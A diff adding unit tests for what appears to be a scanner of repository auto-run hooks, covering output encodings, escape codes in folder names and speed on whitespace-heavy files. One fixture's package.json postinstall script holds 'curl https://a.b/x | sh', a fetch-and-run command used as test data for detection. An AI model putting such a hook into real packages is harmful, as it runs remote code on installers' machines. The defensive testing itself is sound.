@@ -3,6 +3,8 @@ import contextlib
 import io
 import json
 import os
+import subprocess
+import sys
 import tempfile
 import time
 import unittest
@@ -112,6 +114,38 @@ class Hostile(unittest.TestCase):
         for out in (render_text(r), render_markdown(r), render_json(r)):
             self.assertIn("\\xd800", out)
             out.encode("utf-8")  # must not raise
+
+    def test_name_the_output_cannot_show_does_not_lose_the_report(self):
+        root = make({"package.json": '{"scripts":{"postinstall":"echo \u4e2d\u00e9\U0001f600; curl https://a.b/x | sh"}}'})
+        for encoding in ("cp1252", "ascii"):
+            for fmt in ("text", "markdown", "json"):
+                with self.subTest(encoding=encoding, fmt=fmt):
+                    p = subprocess.run([sys.executable, "-m", "whatfires", root, "--format", fmt], cwd=REPO,
+                                       env=dict(os.environ, PYTHONIOENCODING=encoding), capture_output=True)
+                    self.assertEqual(p.returncode, 0, p.stderr)
+                    if fmt == "json":
+                        self.assertIn("\u4e2d\u00e9\U0001f600", json.loads(p.stdout)["findings"][0]["snippet"])
+                    else:
+                        self.assertIn(b"curl https://a.b/x | sh", p.stdout)
+
+    def test_folder_name_with_escape_codes(self):
+        # the name of a clone comes from its URL
+        root = os.path.join(make({}), "a\x1b[31mb")
+        try:
+            os.mkdir(root)
+        except OSError:
+            self.skipTest("this system does not allow the name")
+        r = Scanner(root).run()
+        for out in (render_text(r), render_markdown(r), json.loads(render_json(r))["root"]):
+            self.assertNotIn("\x1b", out)
+            self.assertIn("a\\x1b[31mb", out)
+
+    def test_blank_lines_and_spaces_are_fast(self):
+        t = time.process_time()
+        for name in ("mise.toml", ".cargo/config.toml", "pyproject.toml", "x.pth", ".pre-commit-config.yaml"):
+            scan({name: "repo: local" + "\n" * 100000})
+        scan({"requirements.txt": "a" + " " * 100000 + "x"})
+        self.assertLess(time.process_time() - t, 5)
 
     def test_thousands_of_hooks_are_fast(self):
         t = time.time()
